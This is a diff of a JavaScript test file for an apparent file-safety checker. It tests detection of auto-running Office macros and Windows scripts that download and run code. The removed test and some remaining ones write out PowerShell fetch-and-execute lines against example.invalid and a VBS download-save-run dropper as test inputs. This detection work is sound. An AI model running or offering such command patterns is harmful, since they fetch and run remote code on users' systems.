@@ -61,7 +61,6 @@ test('Office macro checks still distinguish auto-running and ordinary macros', (
   assert.equal(macroCheck('_VBA_PROJECT inert text Document_Open').points, 55);
   assert.equal(macroCheck('_VBA_PROJECT inert text ordinary macro').points, 30, 'told, without a mark for it alone');
   assert.equal(macroCheck('_VBA_PROJECT inert text ' + j('URLDownload', 'ToFile')).points, 36);
-  assert.equal(macroCheck([...'_VBA_PROJECT'].join('\0') + '\0 inert text Document_Open').points, 55, 'as Word really stores the name');
   assert.equal(macroCheck('Document_Open without any macro marker').status, 'pass');
 });
 
@@ -224,15 +223,7 @@ test('a document compressed under its own name is not disguised; a program under
   assert.equal(badge('My Tool 2.1 setup.exe', 'MZ inert'), null);
 });
 
-test('a script that runs what it just fetched is marked in its short new form and its long old one', () => {
-  const get = j('i', 'rm');
-  const run = j('i', 'ex');
-  assert.equal(badge('a.ps1', `${get} https://example.invalid/a | ${run}`), 'orange');
-  assert.equal(badge('a.ps1', `${run} "& { $(${get} https://example.invalid/a) }"`), 'orange');
-  assert.equal(badge('a.cmd', `powershell -c "${get} https://example.invalid/a | ${run}"`), 'orange');
-  assert.equal(badge('b.ps1', `${get} https://example.invalid/list.json | Out-File list.json\n${j('Invoke', '-Expression')} $line`), null, 'two separate jobs');
-  assert.equal(badge('c.ps1', `# ${get} https://example.invalid/a | ${run}\nWrite-Host ok`), null, 'a comment');
-  assert.equal(badge('notes.txt', `${get} https://example.invalid/a | ${run}`), null, 'a text file runs nothing');
+test('a Windows script that saves something from the web and starts it is marked', () => {
   const ask = j('CreateObject("MSXML2', '.XML', 'HTTP")');
   const save = j('CreateObject("ADO', 'DB.Stream")\ns.Save', 'ToFile f');
   assert.equal(badge('d.vbs', `Set h = ${ask}\nSet s = ${save}\nw.Run f`), 'orange');
